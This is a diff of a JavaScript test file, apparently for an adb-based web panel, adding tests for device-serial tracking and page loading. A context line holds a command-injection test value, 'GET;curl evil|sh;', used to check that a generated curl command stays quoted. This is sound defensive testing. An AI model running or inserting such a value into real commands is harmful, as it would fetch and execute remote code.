@@ -120,3 +120,27 @@ test('toCurl del panel entrecomilla el método capturado (inyección al pegar en
   const toCurl = new Function(`${src}; return toCurl;`)();
   assert.equal(toCurl({ method: 'GET;curl evil|sh;', url: 'http://a/b' }), `curl -X 'GET;curl evil|sh;' 'http://a/b'`);
 });
+
+test('startWeb sigue el serial que devuelve getSerial en cada petición', async () => {
+  const fake = await startFakeServer();
+  const adb = makeFakeAdb(fake.port);
+  const prev = process.env.ADB_PATH;
+  process.env.ADB_PATH = adb.path;
+  let cur = 'wsa';
+  const web = await startWeb({ getSerial: async () => cur, verify: false });
+  try {
+    await (await fetch(`http://127.0.0.1:${web.port}/api/apps`)).json();
+    cur = 'wsb';
+    await (await fetch(`http://127.0.0.1:${web.port}/api/apps`)).json();
+    const log = adb.log();
+    assert.ok(log.some((l) => l.startsWith('-s wsa forward')) && log.some((l) => l.startsWith('-s wsb forward')), log.join('\n'));
+  } finally { await web.close(); await close(); await fake.close(); process.env.ADB_PATH = prev; }
+});
+
+test('la página del panel carga aunque todavía no haya dispositivo resuelto', async () => {
+  const web = await startWeb({ getSerial: async () => { throw new Error('hay varios dispositivos'); }, verify: false });
+  try {
+    const r = await fetch(`http://127.0.0.1:${web.port}/`);
+    assert.equal(r.status, 200);
+  } finally { await web.close(); }
+});
